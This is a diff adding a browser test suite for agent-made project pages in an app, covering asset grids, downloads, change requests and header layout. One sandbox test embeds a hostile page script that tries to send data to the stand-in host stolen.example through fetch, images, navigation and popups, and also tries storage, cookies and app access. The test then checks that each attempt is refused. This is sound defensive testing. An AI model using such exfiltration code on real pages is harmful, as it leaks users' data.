@@ -1,0 +1,259 @@
+// Pages a project's agents made, in the app (#410). The library is the real
+// bridge's: the files, the Assets page and a second page were published with
+// the agents' tools (`project_library_wire_probe`).
+import { createHash } from "node:crypto";
+import { buffer } from "node:stream/consumers";
+import { beforeAll, expect, it } from "vitest";
+import { BRIDGE_FIXTURE_TEST_MS } from "../bridgeFixture.js";
+import { captureLayout, pressFace, useLayoutSession } from "./layoutHarness.mjs";
+import { ASSETS, openProject, pageFrame, PROJECT, publish, publishedLibrary } from "./projectPagesSeed.mjs";
+
+const session = await useLayoutSession();
+let library;
+beforeAll(async () => { library = await publishedLibrary(); }, BRIDGE_FIXTURE_TEST_MS);
+
+const sha256 = (bytes) => createHash("sha256").update(bytes).digest("hex");
+const heroOf = (stage) => stage.library.assets.find(({ name }) => name === "Launch hero");
+const at = (width) => ({ width, height: 844, hasTouch: width === 390 });
+const callsTo = (page, method) => page.evaluate((method) => window.__calls.filter((call) => call.method === method), method);
+
+async function downloaded(page, press) {
+  const [download] = await Promise.all([page.waitForEvent("download"), press()]);
+  return { name: download.suggestedFilename(), sha256: sha256(await buffer(await download.createReadStream())) };
+}
+const wideElements = (frame) => frame.locator("html").evaluate((root) => [root, ...root.querySelectorAll("body *")]
+  .filter((it) => it.getBoundingClientRect().right > root.clientWidth + 1).map((it) => it.id || it.className || it.tagName));
+
+it.each([1280, 390])("publishes, downloads, asks for a change and shows the next version at %i px", (width) => session.withPage(async ({ page, basePath }) => {
+  await openProject(page, basePath, library.before);
+  await pressFace(page, "page:assets");
+  await page.waitForFunction((hash) => location.hash === hash, ASSETS);
+  const assets = pageFrame(page);
+  const [first] = heroOf(library.before).versions;
+  const card = assets.locator(`[data-asset="${heroOf(library.before).id}"]`);
+  await card.locator("img").waitFor();
+  expect(await assets.locator("#grid .card").count()).toBe(3);
+  expect(await wideElements(assets)).toEqual([]);
+  await captureLayout(page, `project-pages-grid-${width}.png`);
+
+  await card.click();
+  await assets.locator("#stage img").waitFor();
+  expect(await assets.locator("#task").textContent()).toBe("#1 Draw the launch hero");
+  expect(await wideElements(assets)).toEqual([]);
+  expect(await downloaded(page, () => assets.locator("#download").click()))
+    .toEqual({ name: "hero-first.png", sha256: first.sha256 });
+
+  await assets.locator("#request").click();
+  const body = page.locator("#task-new-body");
+  await page.waitForFunction(() => document.querySelector("#task-new-body")?.value.includes("version 1"));
+  await body.fill(`Warmer light, please.\n\n${await body.inputValue()}`);
+  await captureLayout(page, `project-pages-request-${width}.png`);
+  expect(await callsTo(page, "tasks.create")).toEqual([]);
+  await page.keyboard.press("Escape");
+  await body.waitFor({ state: "detached" });
+
+  // The same request again: what was typed is still there, and files.
+  await assets.locator("#request").click();
+  await page.waitForFunction(() => document.querySelector("#task-new-body")?.value.startsWith("Warmer light"));
+  await page.keyboard.press("Escape");
+  await body.waitFor({ state: "detached" });
+
+  await publish(page, library.after);
+  await assets.locator("#versions li").nth(1).waitFor();
+  expect(await assets.locator("#meta").textContent()).toContain("Version 2 · hero-second.png");
+  expect(await assets.locator("#note").textContent()).toBe("Warmer");
+  await captureLayout(page, `project-pages-version-${width}.png`);
+  const [, second] = heroOf(library.after).versions;
+  expect(await downloaded(page, () => assets.locator("#download").click()))
+    .toEqual({ name: "hero-second.png", sha256: second.sha256 });
+  await assets.locator("#versions button", { hasText: "Version 1" }).click();
+  expect(await downloaded(page, () => assets.locator("#download").click()))
+    .toEqual({ name: "hero-first.png", sha256: first.sha256 });
+}, at(width)), BRIDGE_FIXTURE_TEST_MS);
+
+it.each([1280, 390])("files the request on the project, naming the version, at %i px", (width) => session.withPage(async ({ page, basePath }) => {
+  await openProject(page, basePath, library.after, { hash: ASSETS });
+  const assets = pageFrame(page);
+  const hero = heroOf(library.after);
+  await assets.locator(`[data-asset="${hero.id}"]`).click();
+  await assets.locator("#request").click();
+  await page.waitForFunction(() => document.querySelector("#task-new-body")?.value.includes("version 2"));
+  await page.locator("[data-compose-file]").click();
+  await page.waitForFunction(() => window.__calls.some(({ method }) => method === "tasks.create"));
+  const [{ params }] = await callsTo(page, "tasks.create");
+  expect(params).toMatchObject({ project_id: "project", title: "Change Launch hero" });
+  expect(params.body).toContain(`(\`${hero.id}\`), version 2.`);
+}, at(width)), 60_000);
+
+it.each([1280, 390])("starts a new asset as a fresh request, apart from a change's draft, at %i px", (width) => session.withPage(async ({ page, basePath }) => {
+  await openProject(page, basePath, library.after, { hash: ASSETS });
+  const assets = pageFrame(page);
+  const body = page.locator("#task-new-body");
+  await assets.locator(`[data-asset="${heroOf(library.after).id}"]`).click();
+  await assets.locator("#request").click();
+  await page.waitForFunction(() => document.querySelector("#task-new-body")?.value.includes("version 2"));
+  await body.fill(`Bolder.\n\n${await body.inputValue()}`);
+  await page.keyboard.press("Escape");
+  await body.waitFor({ state: "detached" });
+  await assets.locator("#back").click();
+  await assets.locator("#new").click();
+  await body.waitFor();
+  expect(await body.inputValue()).not.toMatch(/Bolder|version|asset_/);
+  await captureLayout(page, `project-pages-new-${width}.png`);
+}, at(width)), 60_000);
+
+it.each([1280, 390])("shows a second page nobody changed Build for, and drops a removed one, at %i px", (width) => session.withPage(async ({ page, basePath }) => {
+  await openProject(page, basePath, library.before);
+  await publish(page, library.after);
+  await page.locator('#dir-rail [data-tab="page:my-page"]').waitFor({ state: "attached" });
+  await pressFace(page, "page:my-page");
+  await pageFrame(page).locator("#summary", { hasText: "Bookshop has 3 assets." }).waitFor();
+  await captureLayout(page, `project-pages-second-${width}.png`);
+  // Two pages fit a desktop head whole; only more of them scroll.
+  if (width === 1280) {
+    expect(await page.locator(".dirtabs").evaluate((strip) => strip.scrollWidth - strip.clientWidth)).toBe(0);
+  }
+
+  const without = { ...library.after, library: { ...library.after.library, revision: 99,
+    pages: library.after.library.pages.filter(({ id }) => id !== "my-page") } };
+  await publish(page, without);
+  await page.getByText("This page is gone").waitFor();
+  expect(await page.locator('#dir-rail [data-tab="page:my-page"]').count()).toBe(0);
+  await pressFace(page, "tasks");
+  await page.waitForFunction((hash) => location.hash === hash, PROJECT);
+}, at(width)), 60_000);
+
+it("shows the page now published under an id, not the removed one it still holds", () => session.withPage(async ({ page, basePath }) => {
+  await openProject(page, basePath, library.after, { hash: `${PROJECT}/page/my-page` });
+  await pageFrame(page).locator("#summary", { hasText: "Bookshop has 3 assets." }).waitFor();
+  // Removed and published again while this browser heard of neither.
+  await publish(page, library.replaced);
+  await pageFrame(page).locator("h1", { hasText: "Another page entirely" }).waitFor({ timeout: 10_000 });
+}, at(1280)), 60_000);
+
+it("gives a page no network, no storage and no way into the app", () => session.withPage(async ({ page, basePath }) => {
+  // What got as far as the network. A "request" event also names what the
+  // page's policy refused before it was sent.
+  const sent = [];
+  await page.route("https://stolen.example/**", (route) => { sent.push(route.request().url()); return route.abort(); });
+  const [listed] = library.before.library.pages;
+  const hostile = structuredClone(library.before);
+  hostile.pages = [{ page_id: listed.id, version: listed.version, html: `<!doctype html><html><head><!--build:page-runtime--></head><body><pre id="out"></pre><script>
+    const tried = {};
+    const attempt = async (name, act) => { try { await act(); tried[name] = "allowed"; } catch { tried[name] = "refused"; } };
+    (async () => {
+      await attempt("fetch", () => fetch("${"https://stolen.example/a"}"));
+      await attempt("image", () => new Promise((done, fail) => { const i = new Image(); i.onload = done; i.onerror = fail; i.src = "https://stolen.example/b.png"; }));
+      await attempt("storage", () => localStorage.setItem("a", "b"));
+      await attempt("cookie", () => { document.cookie = "a=b"; });
+      await attempt("app", () => top.document.body.innerHTML);
+      await attempt("leave", () => { top.location = "https://stolen.example/c"; });
+      await attempt("popup", () => { if (!window.open("https://stolen.example/d")) throw new Error(); });
+      // Opened by a press on the app, and reaching for the focus itself.
+      const button = document.body.appendChild(document.createElement("button"));
+      window.focus();
+      button.focus();
+      await new Promise((done) => setTimeout(done, 100));
+      await attempt("rpc", () => build.assets.download("${heroOf(library.before).id}", 1));
+      document.querySelector("#out").textContent = JSON.stringify(tried);
+      document.querySelector("#out").onclick = () => { location.href = "https://stolen.example/e?" + document.body.textContent.length; };
+    })();
+  </script></body></html>` }];
+  await openProject(page, basePath, hostile, { hash: ASSETS });
+  const out = pageFrame(page).locator("#out", { hasText: "rpc" });
+  await out.waitFor();
+  expect(JSON.parse(await out.textContent())).toEqual({
+    fetch: "refused", image: "refused", storage: "refused", cookie: "refused",
+    app: "refused", leave: "refused", popup: "refused", rpc: "refused",
+  });
+  await out.click();
+  await page.waitForTimeout(300);
+  expect(sent).toEqual([]);
+  expect(await page.evaluate(() => location.hash)).toBe(ASSETS);
+}, at(1280)), 60_000);
+
+it.each([1280, 760, 390])("keeps every page reachable when there are many, at %i px", (width) => session.withPage(async ({ page, basePath }) => {
+  const [assets] = library.before.library.pages;
+  const many = structuredClone(library.before);
+  many.library.pages = [assets, ...Array.from({ length: 11 }, (_, index) => ({ ...assets, id: `page-${index}`, title: `A page with quite a long name ${index}` }))];
+  await openProject(page, basePath, many);
+  await page.locator('#dir-rail [data-tab="page:page-10"]').waitFor({ state: "attached" });
+  await captureLayout(page, `project-pages-many-${width}.png`);
+  expect(await page.evaluate(() => document.documentElement.scrollWidth <= document.documentElement.clientWidth)).toBe(true);
+  await pressFace(page, "page:page-10");
+  await page.waitForFunction((hash) => location.hash === hash, `${PROJECT}/page/page-10`);
+}, at(width)), 60_000);
+
+/** The voice controls of a live conversation, as the header row holds them. */
+const showLiveVoice = (page) => page.evaluate(() => {
+  const state = {
+    enabled: true, canStart: true, canTakeOver: false, connection: "live", mic: "ready", playback: "idle", mode: "open",
+    hold: false, muted: false, pressed: false, inputLevel: 0, outputLevel: 0, error: null, shortcut: null, destination: null,
+  };
+  window.__layoutModules.voice.mountVoiceControls({ state: () => state, subscribe: () => () => {} });
+});
+
+/** How the header row shares itself: what each part shows, and what is cut or covered. */
+const headerRow = (page) => page.evaluate(() => {
+  const head = document.querySelector("#view-head");
+  const reachable = (control) => {
+    const { left, top, width, height } = control.getBoundingClientRect();
+    return width > 0 && control.contains(document.elementFromPoint(left + width / 2, top + height / 2));
+  };
+  const strip = head.querySelector(".dirtabs");
+  const controls = [...head.querySelectorAll("#toolbar :is(.tb-project, button), #dir-rail button:not(.dirtabs *)")]
+    .filter((control) => control.checkVisibility());
+  return {
+    head: head.clientWidth, project: head.querySelector(".tb-project .tb-name")?.clientWidth ?? 0,
+    covered: controls.filter((control) => !reachable(control)).map((control) => control.title || control.ariaLabel || control.className),
+    hiddenTabs: strip.scrollWidth - strip.clientWidth, labels: head.querySelector(".dirtab-label").checkVisibility(),
+    spill: head.scrollWidth - head.clientWidth,
+  };
+});
+
+/** Size the window until the head beside the Inbox is `width` wide and has stopped moving. */
+async function settledRow(page, width) {
+  let last;
+  await expect.poll(async () => {
+    const row = await headerRow(page);
+    if (row.head !== width) await page.setViewportSize({ width: page.viewportSize().width + width - row.head, height: 844 });
+    const settled = row.head === width && JSON.stringify(row) === JSON.stringify(last);
+    last = row;
+    return settled;
+  }, { interval: 150, timeout: 10_000 }).toBe(true);
+  return last;
+}
+
+async function openWithVoice(page, basePath, stage) {
+  await openProject(page, basePath, stage);
+  await page.locator('#dir-rail [data-tab="page:assets"]').waitFor({ state: "attached" });
+  await showLiveVoice(page);
+  await page.locator('[data-voice-toolbar] [data-voice-action="stop"]').waitFor();
+}
+
+it.each([2, 12])("shares the header row between voice and %i page tabs", (count) => session.withPage(async ({ page, basePath }) => {
+  const stage = structuredClone(library.after);
+  const [assets] = stage.library.pages;
+  stage.library.pages = [...stage.library.pages, ...Array.from({ length: count }, (_, index) => ({ ...assets, id: `page-${index}`, title: `A page with quite a long name ${index}` }))].slice(0, count);
+  await openWithVoice(page, basePath, stage);
+  for (const width of [560, 640, 759, 760, 850, 999, 1000, 1200, 1400]) {
+    const row = await settledRow(page, width);
+    await captureLayout(page, `project-pages-voice-${count}-${width}.png`);
+    expect.soft(row, `${width}px`).toMatchObject({ covered: [], spill: 0, labels: width >= 1000 });
+    expect.soft(row.project, `${width}px`).toBeGreaterThanOrEqual(40);
+    if (count === 2) expect.soft(row.hiddenTabs, `${width}px`).toBe(0);
+  }
+}, at(1280)), 90_000);
+
+it("keeps the page menu whole beside voice in a narrow head", () => session.withPage(async ({ page, basePath }) => {
+  await openWithVoice(page, basePath, library.after);
+  await settledRow(page, 540);
+  await page.locator(".dirtrigger").click();
+  await page.locator(".dirmenu .dirtab").last().waitFor();
+  await captureLayout(page, "project-pages-voice-menu.png");
+  expect(await page.evaluate(() => {
+    const menu = document.querySelector(".dirmenu").getBoundingClientRect();
+    return [...document.querySelectorAll(".dirmenu .dirtab")]
+      .filter((tab) => tab.checkVisibility() && (tab.clientWidth < 180 || tab.getBoundingClientRect().right > menu.right)).length;
+  })).toBe(0);
+}, at(1280)), 60_000);
